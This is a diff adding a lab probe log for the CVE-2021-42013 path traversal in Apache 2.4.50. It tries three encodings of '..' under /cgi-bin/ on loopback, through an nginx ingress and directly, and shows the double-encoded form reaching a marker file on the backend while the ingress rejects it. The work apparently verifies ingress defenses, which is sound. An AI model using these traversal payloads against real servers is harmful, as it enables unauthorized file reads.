@@ -1,0 +1,42 @@
+# CVE-2021-42013 marker-probe encodings, 2026-11-09 (loopback only, read-only)
+# clone armu-acb (Apache 2.4.50) backend 127.0.0.1:19036 ; ingress 127.0.0.1:80 Host case-acb.lab.test:18080
+== /cgi-bin/%2e%2e/rq-c1-marker.txt
+ingress: status=404 bytes=196
+<!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
+<html><head>
+<title>404 Not Found</title>
+</head><body>
+<h1>Not Found</h1>
+<p>The requested URL was not found on this server.</p>
+direct : status=404 bytes=196
+<!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
+<html><head>
+<title>404 Not Found</title>
+</head><body>
+<h1>Not Found</h1>
+<p>The requested URL was not found on this server.</p>
+== /cgi-bin/%252e%252e/rq-c1-marker.txt
+ingress: status=404 bytes=196
+<!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
+<html><head>
+<title>404 Not Found</title>
+</head><body>
+<h1>Not Found</h1>
+<p>The requested URL was not found on this server.</p>
+direct : status=404 bytes=196
+<!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
+<html><head>
+<title>404 Not Found</title>
+</head><body>
+<h1>Not Found</h1>
+<p>The requested URL was not found on this server.</p>
+== /cgi-bin/%%32%65%%32%65/rq-c1-marker.txt
+ingress: status=400 bytes=157
+<html>
+<head><title>400 Bad Request</title></head>
+<body>
+<center><h1>400 Bad Request</h1></center>
+<hr><center>nginx/1.26.3</center>
+</body>
+direct : status=200 bytes=17
+RQ-C1-POC-MARKER
